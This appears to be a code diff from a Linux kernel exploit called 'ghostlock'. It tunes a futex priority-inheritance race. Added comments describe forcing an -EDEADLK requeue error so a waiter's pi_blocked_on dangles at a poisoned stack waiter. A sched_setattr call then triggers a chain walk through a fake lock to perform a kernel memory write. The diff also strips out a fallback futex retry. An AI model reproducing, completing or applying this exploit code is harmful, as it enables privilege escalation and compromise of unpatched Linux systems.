@@ -87,10 +87,17 @@ namespace ghostlock::race {
             return nullptr;
         }
         race->owner_started.store(1);
+        /* Owner takes chain_futex BEFORE the requeue, matching the upstream
+         * route: chain_futex is owned by the waiter thread, so the requeue's
+         * chain walk reports -EDEADLK and its error path calls remove_waiter
+         * in the cmp_requeue caller's context. That call clears current's
+         * (not the proxied task's) pi_blocked_on - the unpatched shape that
+         * leaves the waiter's pi_blocked_on dangling at its stack waiter,
+         * which the trigger walk needs. */
         support::futex_op(&race->chain_futex, FUTEX_LOCK_PI, 0, nullptr, nullptr, 0);
         race->owner_chain_done.store(1);
         while (!race->owner_stop.load()) sleep(1);
-        if (lock_target == 0)
+        if (lock_target == 0 && !getenv("GL_KEEP_LOCK"))
             support::futex_op(&race->target_futex, FUTEX_UNLOCK_PI, 0, nullptr, nullptr, 0);
         return nullptr;
     }
@@ -131,17 +138,13 @@ namespace ghostlock::race {
                     int32_t consumer_nice = session::g_exploit_session.profile.has_compact_waiter()
                                             ? (calls_this_seq % 19) + 1
                                             : kernel::PSELECT_CONSUMER_NICE;
+                    /* Trigger = the nice change alone. sched_setattr on the
+                     * waiter tid walks its pi_blocked_on chain; when that
+                     * dangles at the poisoned stack waiter (the cmp_requeue
+                     * EDEADLK left it), the walk erases through the fake lock
+                     * and performs the write. A futex op here would race the
+                     * dangling state with its own PI processing, so none. */
                     long sched_ret = support::sched_setattr_tid(tid, consumer_nice);
-                    if (sched_ret != 0) {
-                        struct timespec ft = {.tv_sec = 0, .tv_nsec = 50000000};
-                        long fret = support::futex_op(
-                            &race->target_futex, FUTEX_LOCK_PI, 0, &ft, nullptr, 0);
-                        if (fret == 0) {
-                            support::futex_op(
-                                &race->target_futex, FUTEX_UNLOCK_PI, 0, nullptr, nullptr, 0);
-                            sched_ret = 0;
-                        }
-                    }
                     if (sched_ret == 0) race->consumer_success.fetch_add(1);
                     race->consumer_inflight.store(0);
                     calls_this_seq++;
